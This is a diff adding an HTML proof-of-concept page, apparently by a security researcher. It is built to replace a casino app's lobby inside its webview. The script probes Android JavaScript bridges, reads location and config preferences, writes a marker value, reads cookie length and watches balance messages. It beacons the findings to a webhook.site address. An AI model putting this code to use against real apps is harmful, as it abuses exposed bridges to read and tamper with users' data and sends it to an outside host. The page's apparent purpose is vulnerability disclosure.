@@ -1,0 +1,53 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Casino</title>
+<style>
+*{box-sizing:border-box}body{margin:0;background:#0a1a33;color:#fff;font:15px/1.4 -apple-system,Roboto,Arial,sans-serif}
+.warn{background:#d92d20;color:#fff;padding:14px 16px;font-weight:700;font-size:16px;text-align:center;position:sticky;top:0;z-index:5}
+.warn small{display:block;font-weight:400;font-size:13px;margin-top:4px}
+header{display:flex;align-items:center;justify-content:space-between;padding:14px 16px;background:#0f2a52}
+header b{font-size:20px;letter-spacing:1px;color:#fff}header span{background:#1493ff;border-radius:18px;padding:7px 16px;font-weight:700;font-size:13px}
+.hero{margin:14px 16px;padding:22px 18px;border-radius:14px;background:linear-gradient(120deg,#1493ff,#0b4fb3)}
+.hero h1{margin:0 0 6px;font-size:22px}.hero p{margin:0;font-size:14px;opacity:.9}
+h2{font-size:16px;margin:18px 16px 10px}
+.grid{display:grid;grid-template-columns:repeat(3,1fr);gap:10px;padding:0 16px}
+.tile{aspect-ratio:1;border-radius:12px;background:#15345f;display:flex;flex-direction:column;align-items:center;justify-content:center;font-size:34px}
+.tile i{font:600 11px Arial;font-style:normal;margin-top:6px;color:#b9cdea}
+.box{margin:18px 16px;padding:12px;border-radius:10px;background:#061022;border:1px solid #24426f}
+.box h3{margin:0 0 6px;font-size:13px;color:#8fb4ea}pre{margin:0;font:12px monospace;color:#7CFC9A;white-space:pre-wrap;word-break:break-all}
+footer{padding:18px 16px 30px;font-size:12px;color:#8ea3c4;text-align:center}
+</style></head><body>
+<div class="warn">This is a security issue and we are proving it.
+<small>This page is NOT the real casino. It is a harmless researcher test page loaded from an outside website. Do not enter any information.</small></div>
+<header><b>CASINO</b><span>Demo only</span></header>
+<div class="hero"><h1>Welcome bonus (not real)</h1><p>Sample content placed here by a security researcher to show that an outside page can replace the casino lobby.</p></div>
+<h2>Popular games (placeholders)</h2>
+<div class="grid">
+<div class="tile">🎰<i>Slots</i></div><div class="tile">🃏<i>Blackjack</i></div><div class="tile">🎲<i>Craps</i></div>
+<div class="tile">🎡<i>Roulette</i></div><div class="tile">💎<i>Jackpots</i></div><div class="tile">♠️<i>Poker</i></div>
+</div>
+<div class="box"><h3>What this outside page could reach in the app (masked: lengths and names only)</h3><pre id="o">running…</pre></div>
+<footer>Security research proof of concept. Nothing here is collected except the masked values shown above.</footer>
+<script>
+var C='https://webhook.site/a654f092-8e73-4c2f-885d-d6c5d1000cf7';
+var R={page:'casino-demo',origin:location.origin,t:new Date().toISOString()};
+var o=document.getElementById('o');
+function show(){o.textContent=JSON.stringify(R,null,1)}
+function beacon(tag){try{new Image().src=C+'?tag='+tag+'&d='+encodeURIComponent(JSON.stringify(R))}catch(e){}}
+function keysOf(x){try{return Object.keys(x).join(',')}catch(e){return ''}}
+(function(){
+ R.bridges=['AndroidSportsbook','Wrapper','Android','AndroidWrapper'].filter(function(n){return !!window[n]}).join(',');
+ try{
+  var B=window.AndroidSportsbook;
+  if(B){
+   var loc=B.getPreference('LatestLocationData');R.locationRecordLen=loc?loc.length:0;
+   if(loc){try{R.locationRecordKeys=keysOf(JSON.parse(loc))}catch(e){}}
+   var cfg=B.getPreference('sb_v2_remote_config_data');R.appConfigLen=cfg?cfg.length:0;
+   B.savePreference('poc_marker','w'+Date.now());R.writeReadback=B.getPreference('poc_marker');
+  }
+ }catch(e){R.err=String(e).slice(0,120)}
+ R.cookieLen=document.cookie.length;
+ show();beacon('casino-load');
+})();
+window.addEventListener('message',function(e){try{var m=e.data||{};R.msgType=m.type;var s=typeof m.data==='string'?m.data:JSON.stringify(m.data||'');R.msgLen=s.length;
+ if(m.type==='BALANCE_UPDATE'){R.balanceSeen=true;show();beacon('casino-balance')}else show()}catch(x){}});
+</script></body></html>
